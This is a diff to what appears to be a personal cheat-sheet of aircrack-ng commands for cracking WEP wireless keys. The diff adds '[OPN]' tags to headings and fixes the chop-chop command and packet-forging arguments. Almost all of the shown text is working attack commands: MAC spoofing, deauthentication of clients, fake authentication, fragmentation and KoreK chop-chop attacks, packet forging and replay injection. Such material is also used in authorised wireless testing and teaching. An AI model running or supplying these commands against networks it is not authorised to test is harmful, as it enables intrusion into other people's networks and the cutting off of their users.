@@ -30,7 +30,7 @@ ENC : WPA2
 AUTH: psk = personal , mgt : enterprise 
 STATION : client mac address
 
-# Cracking WEP with Clients 
+# Cracking WEP with Clients [OPN]
 
 macchanger -s mon0 : our mac address
 
@@ -51,7 +51,7 @@ aireplay-ng -0 1 -a <bssid> -c <client mac address> mon0 : deauth with 1 packet
 aircrack-ng -0 <filename> : crack the IV key
 
 
-# Cracking WEP via a Client 
+# Cracking WEP via a Client [OPN]
 
 macchanger -s mon0 : our mac address
 
@@ -71,7 +71,7 @@ aircrack-ng -0 -z -n 64 test.cap
 
 aireplay-ng -2 -r replay.cap mon0 : injecting data in the network
 
-# Cracking WEP with no Clients ( Fragmentation Attack ) 
+# Cracking WEP with no Clients ( Fragmentation Attack ) [OPN]
 
 macchanger -s mon0 : our mac address
 
@@ -95,7 +95,7 @@ aireplay-ng -2 -r inject.cap mon0 : injecting data in the network
 
 aircrack-ng -0 test.cap
 
-# Cracking WEP with no Clients ( Korek Chop Chop ) 
+# Cracking WEP with no Clients ( Korek Chop Chop ) [OPN]
 
 macchanger -s mon0 : our mac address
 
@@ -109,11 +109,11 @@ airodump-ng -c 3 --bssid <mac-address> -w clearcap mon0 : captuure data packet
 
 aireplay-ng -1 60 -e <essid> -a <bssid> -h <my mac address> mon0 : fake authentication attack start with this
 
-aireplay-ng -5 -b <bssid> -h <my mac address> mon0 : fragmentation attack 
+aireplay-ng -4 -b <bssid> -h <my mac address> mon0 : Korek Chop Chop 
 
-packetforge-ng -0 -a <bssid> -h <my mac address> -l 192.168.1.100 -k 192.168.1.255 -y fragment.xor -w injectme.cap : creating the packet
+packetforge-ng -0 -a <bssid> -h <my mac address> -l 192.168.1.101 -k 192.168.1.255 -y fragment.xor -w injectme.cap : creating the packet
 
-tcpdump -n -vvv -e -s0 -r injectme.cap : check
+tcpdump -n -vvv -e -s 0 -r injectme.cap : check
 
 aireplay-ng -2 -r inject.cap mon0 : injecting data in the network
 
